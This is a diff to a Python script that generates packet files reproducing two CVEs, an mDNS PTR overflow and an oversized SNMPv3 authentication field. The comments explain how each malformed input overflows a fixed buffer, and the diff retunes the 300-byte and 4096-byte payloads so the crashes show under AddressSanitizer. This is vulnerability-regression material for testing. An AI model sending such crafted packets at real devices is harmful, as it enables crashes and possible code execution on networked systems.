@@ -71,11 +71,10 @@ def integer(value: int) -> bytes:
 
 def mdns_reproducer() -> bytes:
     service_owner = wire_name(["_http", "_tcp", "local"])
-    instance_owner = wire_name(["node", "_http", "_tcp", "local"])
-    ptr_answer = dns_rr(service_owner, 12, instance_owner)
-    # The zero-length SRV RDATA makes the vulnerable code subtract the six-byte SRV prefix.
-    srv_answer = dns_rr(instance_owner, 33, b"")
-    dns = struct.pack("!HHHHHH", 0, 0x8400, 0, 2, 0, 0) + ptr_answer + srv_answer
+    # An invalid DNS label forces the fallback memcpy. 300 bytes exceed the
+    # 256-byte destination while remaining entirely inside the input pbuf.
+    ptr_answer = dns_rr(service_owner, 12, b"\xff" * 300)
+    dns = struct.pack("!HHHHHH", 0, 0x8400, 0, 1, 0, 0) + ptr_answer
     frame = eth(0x0800, ip4(17, udp(5353, 5353, dns), bytes.fromhex("e00000fb"), ttl=255), MDNS_MAC)
     return frame
 
@@ -88,7 +87,9 @@ def snmpv3_reproducer() -> bytes:
         + integer(0)
         + integer(0)
         + tlv(0x04, b"lab")
-        + tlv(0x04, b"A" * 64)
+        # The 12-byte field sits inside a larger stack request object. A
+        # 4096-byte value crosses the object boundary so ordinary ASan reports it.
+        + tlv(0x04, b"A" * 4096)
         + tlv(0x04, b""),
     )
     security_parameters = tlv(0x04, usm_parameters)
@@ -100,7 +101,7 @@ def snmpv3_reproducer() -> bytes:
 
 def expected() -> dict[str, bytes]:
     return {
-        "mdns-cve-2026-112062-srv-rdlen-zero.bin": mdns_reproducer(),
+        "mdns-cve-2026-112062-ptr-rdlen-300.bin": mdns_reproducer(),
         "snmpv3-cve-2026-8836-authparams-oversized.bin": snmpv3_reproducer(),
     }
 
